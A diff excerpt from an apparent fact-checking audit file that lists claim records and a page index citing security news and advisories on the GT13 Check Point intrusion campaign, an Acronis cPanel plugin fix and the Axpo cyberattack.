+      - "https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign :: …[CVE-2026-16232](https://viz.greynoise.io/cves/CVE-2026-16232) (Check Point SmartConsole auth bypass to Run Script), the actor launched over 100 management tasks on multiple Check Point Management Servers. This included copying the firewall database and the Internal CA, minting a new certificate (pivot.p12), and unloading security policies (which would disa…"
+      - "https://www.bleepingcomputer.com/news/security/hackers-compromise-check-point-servers-in-22-organizations/ :: …e activity as GT13 and confirmed it was ongoing between October 17 and November 2, when their visibility ended. However, given the threat actor's persistent access to Check Point devices, they believe the campaign remains active. GreyNoise says the 22 victim organizations are spread across 17 countries, and show no clear evidence of specific targeting. They…"
+  - claim_id: "ded1e94213"
+    entry: 2026-11-25/greynoise-gt13-check-point-management-servers
+    surface: "section 2026-12-20T15:36:31Z"
+    kind: cited
+    text: "GreyNoise saw GT13's access until its visibility ended around 2026-11-02 and says it expects the campaign is ongoing; it lists seven sectors as examples, not as a complete count ("
+    urls: ["https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign"]
+    tags: [date, count]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign :: …ompromised assets. - Our visibility into this attack activity stopped around November 2nd, 2026, but given the actor’s persistent access to victim Check Point devices, we expect that this intrusion campaign is ongoing. - We are working with international government partners and CERTs to share relevant intelligence and notify the victims. ## Observed Attacker…"
+  - claim_id: "2775fb0490"
+    entry: 2026-11-25/greynoise-gt13-check-point-management-servers
+    surface: "record 2026-12-20T15:36:31Z"
+    kind: record-summary
+    text: "GreyNoise's visibility ended around 2026-11-02, and it lists seven sectors as examples."
+    tags: [date, count]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json :: …cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines.\", \"dueDate\": \"2026-11-02\", \"knownRansomwareCampaignUse\": \"Unknown\", \"forensicTriage\": \"Yes\", \"notes\": \"https:\\/\\/hub.ivanti.com\\/s\\/article\\/Secur…"
+      - "https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign :: …at activity using our Global Observatio\" - \"2026-11-02: …onfirmed attack activity between October 17th and November 2nd, 2026, impacting at least 22 distin…\" - \"2026-10-02: 2026-10-02 13:17:45 UTC\" - \"2026-10-05: 2026-10-05 12:21:30 UTC\" GreyNoise tracks threat activity using our Global Observation Grid (GOG), a sensor network designed to attract adversarial…"
+  - claim_id: "3464d2c649"
+    entry: 2026-12-04/acronis-backup-plugin-for-cpanel-whm-and-plesk-extension-cve
+    surface: "section 2026-12-19T04:47:40Z"
+    kind: cited
+    text: "); the notice, updated on 2026-12-17, gives 1.9.3.1039 (HF5), with five high and one medium fix ("
+    urls: ["https://security-advisory.acronis.com/updates/UPD-2612-a721-d5bc"]
+    tags: [date, version, count, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://security-advisory.acronis.com/updates/UPD-2612-a721-d5bc :: # UPD-2612-a721-d5bc: Acronis Backup plugin for cPanel & WHM version 1.9.3 HF5 Published: 2026-12-15T16:00:00Z · Updated: 2026-12-17T12:00:00Z Product: Acronis Backup plugin for cPanel & WHM (Linux) ## Description This update contains fixes for 5 high and 1 medium severity security vulnerabilities. We recommend that all users install it. Fixed build: 1.9.3.1…"
+  - claim_id: "c7da39e55f"
+    entry: 2026-12-04/acronis-backup-plugin-for-cpanel-whm-and-plesk-extension-cve
+    surface: "record 2026-12-20T15:44:06Z"
+    kind: record-summary
+    text: "The fixed-build clause names the notice's own revision date instead of the date it was read."
+    tags: [revision, fix]
+    why: class-sweep
+    fetch: cache
+  - claim_id: "e43ec493c1"
+    entry: 2026-12-17/axpo-switzerland-s-largest-electricity-producer-confirms
+    surface: "sourcing_note"
+    kind: frontmatter
+    text: "SRF and watson.ch carry agency copy (SDA, AWP) of one Axpo statement and Aargauer Politik reports the same statement, so the three are one source in substance with Axpo's own media release of 2026-12-16."
+    tags: [date, count, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.srf.ch/news/schweiz/massnahmen-eingeleitet-axpo-von-cyberangriff-betroffen-stromversorgung-laeuft-normal :: date_published: \"2026-12-16\" # meta datepublished date_modified: \"2026-12-16\" # meta datemodified - Der Energiekonzern Axpo ist Opfer eines Cyberangriffs geworden. - Die Stromversorgung ist dadurch jedoch nicht beeinträchtigt. - Die Netze und Kraftwerke seien nicht betroffen und liefen reibungslos, teilte das Unternehmen mit. Axpo ergreife alle notwendigen M…"
+      - "https://www.watson.ch/wirtschaft/schweiz/326298761-axpo-von-cyberangriff-betroffen-stromversorgung-laeuft-normal :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Axpo von Cyberangriff betroffen – Stromversorgung läuft normal Die Welle von Cyberangriffen auf Schweizer Unternehmen hat auch den Energiekonzern Axpo erfasst. Betroffen ist damit ein Unternehmen, das für die Sicherheit der Schweizer Stromversorgung von…"
+  - claim_id: "cc0ec3e919"
+    entry: 2026-12-17/axpo-switzerland-s-largest-electricity-producer-confirms
+    surface: "record 2026-12-20T15:25:21Z"
+    kind: record-summary
+    text: "Axpo's own media release of 2026-12-16 added as the primary source, with SRF corroborating; the sourcing note no longer says the release was not found."
+    tags: [date, fix]
+    why: class-sweep
+    fetch: cache
+    passages:
+      - "https://www.srf.ch/news/schweiz/massnahmen-eingeleitet-axpo-von-cyberangriff-betroffen-stromversorgung-laeuft-normal :: date_published: \"2026-12-16\" # meta datepublished date_modified: \"2026-12-16\" # meta datemodified - Der Energiekonzern Axpo ist Opfer eines Cyberangriffs geworden. - Die Stromversorgung ist dadurch jedoch nicht beeinträchtigt. - Die Netze und Kraftwerke seien nicht betroffen und liefen reibungslos, teilte das Unternehmen mit. Axpo ergreife alle notwendigen M…"
+      - "https://www.watson.ch/wirtschaft/schweiz/326298761-axpo-von-cyberangriff-betroffen-stromversorgung-laeuft-normal :: date_published: \"2026-12-16\" # JSON-LD datePublished date_modified: \"2026-12-16\" # JSON-LD dateModified ## Axpo von Cyberangriff betroffen – Stromversorgung läuft normal Die Welle von Cyberangriffen auf Schweizer Unternehmen hat auch den Energiekonzern Axpo erfasst. Betroffen ist damit ein Unternehmen, das für die Sicherheit der Schweizer Stromversorgung von…"
+pages:  # walk page by page: one call per page greps the passages of all its claims (several pages in one message). body: the fire's cached text, other: the raw page or another reader's copy (a date, sidebar or version table the extract dropped is only there), fetch: fresh = read it again with --fresh, cache = read the body, dates: what the cached page states about itself (a clause reporting a revised figure names the update)
+  "https://sansec.io/research/stylesmuggler-0day": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/574418cfdd60689b.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/574418cfdd60689b.html.txt], dates: "published 2026-09-05, modified 2026-10-15", claims: [7d97665378, 5d9d88cf83, 94d50911a2, 9003ef7a1f, 56c5f7ecc0, cf2d0771bc, 060fbeb0f2, d4cf71afa4, c9c85ab2e0, 85804e7a47, 744f571d37, cfda88bf1d, 1a9dff91bd, dd6857d585, 837a52fc3f, 86c4b63c3a, 5ee91bccec, d0e3f443cf], also: [d178e6283f, 2a84a1ed3a, cd252b5487, ad7ba6aaa6, b57b22e46e, 723cbe9d44, 9e6ca5d6f1]}
+  "https://thehackernews.com/2026/09/unpatched-magento-and-adobe-commerce.html": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/a6f7e900dd408223.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/a6f7e900dd408223.html.txt], dates: "published 2026-09-06, modified 2026-09-06", claims: [ba1c258ecf, 22413ed448, 9f908e3c17, cf2d0771bc, d4cf71afa4], also: [4170160ab7, 32f91b1549]}
+  "https://helpx.adobe.com/security/products/magento/apsb26-146.html": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/575398a084e8bc2c.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/575398a084e8bc2c.html.txt], dates: "published 2026-09-07, prints \"Last updated on Sep 7, 2026\"", claims: [9003ef7a1f, abba4a0625, 86c4b63c3a], also: [e1952e91d3, c2ca415f75]}
+  "https://security-hub.ncsc.admin.ch/#/posts/12915": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/14af1607d2ba96b4.extract.txt, claims: [a3743fc42a], also: [ff083fd0d8]}
+  "https://frenchbreaches.com/alertes/f-d-ration-des-magistrats-des-enseignants-et-du-personnel-de-l-tat-du-valais-fmep-mxuyp6adbr3r46eou3u": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/46df6ba40b62daf9.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/46df6ba40b62daf9.html.txt], dates: "published 2026-12-19, modified 2026-12-20", claims: [63541f63d1]}
+  "https://www.fmep.ch/information-concernant-un-incident-de-cybersecurite/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/cd87eccb455bd756.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/cd87eccb455bd756.html.txt], dates: "published 2026-12-16, modified 2026-12-16", claims: [ad05bc31a7, ac02221070], also: [1af9e66492, b84ce3c5c9]}
+  "https://access.redhat.com/security/cve/CVE-2026-114461": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/7706b68226bd96c1.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/7706b68226bd96c1.html.txt], claims: [174510f1e4, d693551944, 0c23680466], also: [91497b70e2, ba7282ac29]}
+  "https://www.greynoise.io/blog/check-point-security-management-servers-intrusion-campaign": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/6c787a85e2e6a1c1.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/6c787a85e2e6a1c1.html.txt], claims: [ded1e94213], also: [59a3fdbb82]}
+  "https://security-advisory.acronis.com/updates/UPD-2612-a721-d5bc": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/6c6677ef580dacf2.extract.txt, dates: "prints \"Updated: 2026-12-17\"", claims: [3464d2c649]}
+  "https://frenchbreaches.com/alertes/jm-contactless-cyberattaque-fuite-donnees-festivals-suisse-mxv8dig6yhf9q9do59k": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/dadb788542e4777a.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/dadb788542e4777a.html.txt], dates: "published 2026-12-20, modified 2026-12-20", also: [b1827d87bc, 04a5bac362, 885520c092, ac4883b2ff]}
+  "https://censys.com/advisory/cve-2026-127227/": {fetch: fresh, body: work/2026-12-20T1406Z-audit/quote-bodies/31acbd3cee4b3e14.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/31acbd3cee4b3e14.html.txt], dates: "published 2026-12-18, modified 2026-12-18", also: [1da720e3ee]}
+  "https://www.keycloak.org/2026/12/keycloak-2683-released": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/ae85f2f07ebd14d1.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/ae85f2f07ebd14d1.html.txt], dates: "published 2026-12-15", also: [14a6fb38f3]}
+  "https://www.bleepingcomputer.com/news/security/hackers-compromise-check-point-servers-in-22-organizations/": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/5ba708d91b205e45.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/5ba708d91b205e45.html.txt], dates: "published 2026-11-24, modified 2026-11-24", also: [177b47efbc]}
+  "https://www.cisa.gov/sites/default/files/feeds/known_exploited_vulnerabilities.json": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/33ec5703b8636869.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/33ec5703b8636869.html.txt], also: [2775fb0490]}
+  "https://www.srf.ch/news/schweiz/massnahmen-eingeleitet-axpo-von-cyberangriff-betroffen-stromversorgung-laeuft-normal": {fetch: cache, body: work/2026-12-20T1406Z-audit/quote-bodies/d1b65af682b97617.extract.txt, other: [work/2026-12-20T1406Z-audit/quote-bodies/d1b65af682b97617.html.txt, work/2026-12-20T1406Z-audit/quote-bodies/d1b65af682b97617.url.txt], dates: "published 2026-12-16, modified 2026-12-16", also: [e43ec493c1, cc0ec3e919]}
